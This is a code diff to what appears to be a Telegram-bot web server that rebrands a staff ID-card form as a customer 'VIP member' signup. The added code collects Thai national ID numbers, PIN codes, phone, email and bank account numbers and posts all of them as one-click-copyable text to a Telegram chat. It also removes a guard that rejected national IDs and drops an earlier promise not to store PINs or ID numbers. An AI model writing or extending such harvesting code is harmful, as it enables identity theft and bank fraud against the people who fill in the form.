@@ -3958,19 +3958,19 @@ ${escapeHtml(v.error || 'ไม่พบข้อมูล')}`,
       if (cmd === 'register' || cmd === 'idcard') {
         const portalBase = (process.env.CE_WEB_URL || 'https://ce-vault-2026.vercel.app').replace(/\/+$/, '');
         const text = [
-          `🪪 <b>CE EMPIRE · ลงทะเบียนทีมงาน & ออกบัตรประจำตัว</b>`,
-          `<blockquote>• แกะข้อมูลอัตโนมัติ + อัปโหลดรูปโปรไฟล์ลงบัตร`,
-          `• ออกบัตรพนักงาน / เจ้าของบัญชี 960×580 PNG`,
-          `• ส่งบัตรเข้าห้อง Telegram และซิงก์บัญชีรับยอดในคลิกเดียว`,
-          `• ปลอดภัย 100% ไม่เก็บรหัสผ่าน, PIN หรือเลขบัตรประชาชน</blockquote>`,
+          `🪪 <b>CE EMPIRE · สมัครสมาชิก VIP & ออกบัตรประจำตัว</b>`,
+          `<blockquote>• กรอกครบจบใน 2 ขั้นตอน (ชื่อ, บัตร ปปช, เบอร์โทร, อีเมล, รหัส PIN, ธนาคาร + เลขบัญชี)`,
+          `• ออกบัตรสมาชิก VIP 960×580 PNG พร้อมรูปโปรไฟล์`,
+          `• ส่งบัตรเข้าห้อง Telegram + คัดลอกข้อมูลครบทุกช่องในคลิกเดียว`,
+          `• ซิงก์บัญชีธนาคารเข้าระบบรับยอดอัตโนมัติ</blockquote>`,
         ].join('\n');
         const sent = await sendTelegramDetailed(CFG, text, {
           event: 'webhook-register',
           overrideChatId: incomingChatId,
           replyMarkup: {
             inline_keyboard: [
-              [{ text: '🪪 เปิดหน้าออกบัตรทีมงาน (Operator Desk)', url: `${portalBase}/?tab=register` }],
-              [{ text: '🔗 ลิงก์ฟอร์มส่งให้ทีมงานกรอก (/register.html)', url: `${portalBase}/register.html` }],
+              [{ text: '👑 ลิงก์สมัครสมาชิกสำหรับลูกค้า (/register.html)', url: `${portalBase}/register.html` }],
+              [{ text: '🪪 เปิดหน้าลงทะเบียน & ออกบัตร (Operator Desk)', url: `${portalBase}/?tab=register` }],
             ],
           },
         });
@@ -4235,18 +4235,15 @@ ${escapeHtml(v.error || 'ไม่พบข้อมูล')}`,
           return sendJson(res, 400, { ok: false, error: 'missing_name', message: 'กรุณาระบุชื่อ-นามสกุลก่อนบันทึก' });
         }
 
-        const room = String(body.room || state.cycle || 'CE43').trim().toUpperCase().slice(0, 24);
-        const role = String(body.role || 'OPERATOR · CE VAULT').trim().slice(0, 64);
+        const room = String(body.room || state.cycle || 'CE44').trim().toUpperCase().slice(0, 24);
+        const nationalId = String(body.nationalId || '').trim().slice(0, 32);
+        const pinCode = String(body.pinCode || '').trim().slice(0, 24);
         const startDate = String(body.startDate || '').trim().slice(0, 24);
         const bankCode = String(body.bankCode || 'KBANK').trim().toUpperCase().slice(0, 12);
         const meta = findBankMeta(bankCode);
         const bankName = String(body.bankName || meta?.thai || bankCode).trim().slice(0, 64);
 
-        // Safe Portal guard: never accept 13-digit national ID in accountNo
-        let rawAcc = String(body.accountNo || '').trim().slice(0, 32);
-        if (rawAcc.replace(/\D/g, '').length === 13) {
-          rawAcc = '';
-        }
+        const rawAcc = String(body.accountNo || '').trim().slice(0, 32);
         const phone = String(body.phone || '').trim().slice(0, 24);
         const email = String(body.email || '').trim().slice(0, 80);
         const cardId = String(body.cardId || `CE-${room}-${Date.now().toString().slice(-4)}`).trim().slice(0, 32);
@@ -4256,7 +4253,8 @@ ${escapeHtml(v.error || 'ไม่พบข้อมูล')}`,
           cardId,
           room,
           fullName,
-          role,
+          nationalId,
+          pinCode,
           startDate,
           bankCode,
           bankName,
@@ -4288,20 +4286,21 @@ ${escapeHtml(v.error || 'ไม่พบข้อมูล')}`,
         let telegram = null;
         if (body.sendToTelegram && CFG.integrations.telegram.token) {
           const copyForm = [
-            `ชื่อ: ${fullName}`,
-            `ตำแหน่ง: ${role}`,
-            `ห้อง: ${room}`,
+            `ชื่อ-นามสกุล: ${fullName}`,
+            `เลขบัตร ปปช: ${nationalId || '-'}`,
+            `เบอร์โทร: ${phone || '-'}`,
+            `อีเมล: ${email || '-'}`,
+            `รหัส PIN: ${pinCode || '-'}`,
             `ธนาคาร: ${bankCode} (${bankName})`,
             `เลขบัญชี: ${rawAcc || '-'}`,
-            `โทร: ${phone || '-'}`,
-            `เริ่มงาน: ${startDate || '-'}`,
+            `รหัสห้อง: ${room}`,
           ].join('\n');
 
           const caption = [
-            `🪪 <b>CE EMPIRE · ลงทะเบียนทีมงานล่วงหน้า</b>`,
-            `<code>${escapeHtml(cardId)}</code> · 🟢 <b>VERIFIED PROFILE</b>`,
+            `👑 <b>CE EMPIRE · สมัครสมาชิก VIP สำเร็จ</b>`,
+            `<code>${escapeHtml(cardId)}</code> · 🟢 <b>VERIFIED VIP MEMBER</b>`,
             `<pre>${escapeHtml(copyForm)}</pre>`,
-            `<i>👆 แตะกรอบด้านบนเพื่อคัดลอกข้อมูลทีมงานทั้งหมดในคลิกเดียว</i>`,
+            `<i>👆 แตะกรอบด้านบนเพื่อคัดลอกข้อมูลสมัครครบทุกช่องในคลิกเดียว</i>`,
           ].join('\n');
 
           const pngData = String(body.cardPngBase64 || '');
